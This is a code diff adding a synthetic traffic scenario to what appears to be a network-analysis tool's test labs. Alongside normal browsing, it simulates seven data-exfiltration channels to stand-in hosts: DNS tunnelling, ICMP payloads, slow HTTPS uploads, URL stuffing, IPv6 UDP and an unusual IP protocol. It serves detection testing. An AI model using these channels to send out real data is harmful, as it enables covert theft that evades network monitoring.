@@ -1640,6 +1640,86 @@ def moves_lab(t0=0.0):
     return [(t0 + t, f) for t, f in frames]
 
 
+def tls_app(n: int, rng) -> bytes:
+    """n bytes of TLS application data records (looks encrypted: random)."""
+    out = b""
+    while n > 0:
+        k = min(n, 16000)
+        out += b"\x17\x03\x03" + struct.pack("!H", k) + rng.randbytes(k)
+        n -= k
+    return out
+
+
+# What each hidden leak in exfil_lab sends: (device, how, bytes it carries out, where it goes).
+EXFIL = [("192.168.70.21", "DNS tunnel through the office resolver", 80 * 24, "cloud-sync.example"),
+         ("192.168.70.22", "ICMP echo payloads", 30 * 1000, "203.0.113.77"),
+         ("192.168.70.23", "a slow drip over HTTPS", 20 * 1500, "telemetry.vendor-update.example"),
+         ("192.168.70.24", "a connection from outside, answered with data", 60_000, "198.51.100.40"),
+         ("192.168.70.25", "data stuffed into a web address", 3000, "stats.ad-metrics.example"),
+         ("fd00:70::26", "QUIC-looking UDP over IPv6", 20 * 1200, "2001:db8:ffff::26"),
+         ("192.168.70.27", "an unusual IP protocol (253)", 10 * 800, "203.0.113.78")]
+
+
+def exfil_lab(t0=0.0):
+    """An office whose ordinary browsing hides seven small leaks (EXFIL): data leaving through
+    the office's own DNS resolver, ICMP, a slow HTTPS drip, a connection from outside that the
+    device answers with data, a stuffed web address, UDP over IPv6, and an unusual IP protocol.
+    Three people browse normally meanwhile, moving far more data than all the leaks together."""
+    import random
+
+    from anta.tools.pcapgen import BROWSER_CIPHERS, BROWSER_EXTS, tls_client_hello
+
+    rng = random.Random(70)
+    resolver = "192.168.70.1"
+    frames = []
+
+    def https(client, cport, server, sni, up, down, t, sport=443):
+        hello = tls_client_hello(sni, BROWSER_CIPHERS, BROWSER_EXTS, rng=rng)
+        server_hello = b"\x16\x03\x03\x00\x04\x02\x00\x00\x00"
+        exchanges = [(True, hello), (False, server_hello), (True, tls_app(up, rng)), (False, tls_app(down, rng))]
+        frames.extend(tcp_session(client, cport, server, sport, exchanges, t0=t0 + t))
+
+    def lookup(client, name, t, txid):
+        frames.append((t0 + t, udp(client, resolver, 40000 + txid % 20000, 53, dns_query_msg(txid, name))))
+        frames.append((t0 + t + 0.01, udp(resolver, client, 53, 40000 + txid % 20000,
+                                          dns_answer(txid, name, "198.51.100.200", 300))))
+
+    # Ordinary browsing: lookups through the office resolver, then big downloads.
+    for i, (c, name, server) in enumerate([("192.168.70.10", "www.example-news.com", "198.51.100.110"),
+                                           ("192.168.70.11", "mail.example.com", "198.51.100.111"),
+                                           ("192.168.70.12", "video.example-cdn.com", "198.51.100.112")]):
+        for k in range(4):
+            t = i * 7 + k * 300
+            lookup(c, name, t, 100 + i * 10 + k)
+            https(c, 51000 + i * 10 + k, server, name, 4000, 250_000, t + 0.1)
+
+    # 1. A DNS tunnel through the office resolver: data in the names (the resolver sends them on).
+    for k in range(80):
+        lookup("192.168.70.21", f"{rng.randbytes(12).hex()}.{k}.t.cloud-sync.example", 20 + k * 15, 1000 + k)
+    # 2. ICMP echo requests carrying 1000 bytes each.
+    for k in range(30):
+        ping = struct.pack("!HH", 7, k) + rng.randbytes(992)
+        frames.append((t0 + 30 + k * 40, icmp("192.168.70.22", "203.0.113.77", 8, 0, ping)))
+    # 3. A slow drip: a small HTTPS upload every minute.
+    for k in range(20):
+        https("192.168.70.23", 52000 + k, "198.51.100.23", "telemetry.vendor-update.example", 1500, 40, 40 + k * 60)
+    # 4. A connection from outside that the device answers with data (the outside names the device).
+    https("198.51.100.40", 53000, "192.168.70.24", "nas.office.example", 200, 60_000, 500, sport=8443)
+    # 5. Data stuffed into a web address.
+    stuffed = b"GET /pixel.gif?d=" + rng.randbytes(1491).hex().encode() + b" HTTP/1.1\r\nHost: stats.ad-metrics.example\r\n\r\n"
+    frames.extend(tcp_session("192.168.70.25", 54000, "198.51.100.25", 80,
+                              [(True, stuffed), (False, b"HTTP/1.1 204 No Content\r\n\r\n")], t0=t0 + 700))
+    # 6. QUIC-looking UDP over IPv6.
+    for k in range(20):
+        frames.append((t0 + 800 + k * 3, udp6("fd00:70::26", "2001:db8:ffff::26", 55000, 443, b"\xc3" + rng.randbytes(1199),
+                                              "02:00:00:00:00:26", "02:00:00:00:00:01")))
+    # 7. An unusual IP protocol.
+    for k in range(10):
+        frames.append((t0 + 900 + k * 20, ipv4("192.168.70.27", "203.0.113.78", 253, rng.randbytes(800))))
+    frames.sort(key=lambda f: f[0])
+    return frames
+
+
 def software_lab(t0=0.0):
     """A small office whose traffic says what software it runs (anta/software.py): an old
     Windows 7 browser, an Ubuntu 20.04 machine updating, an old Python, a web server on a flawed
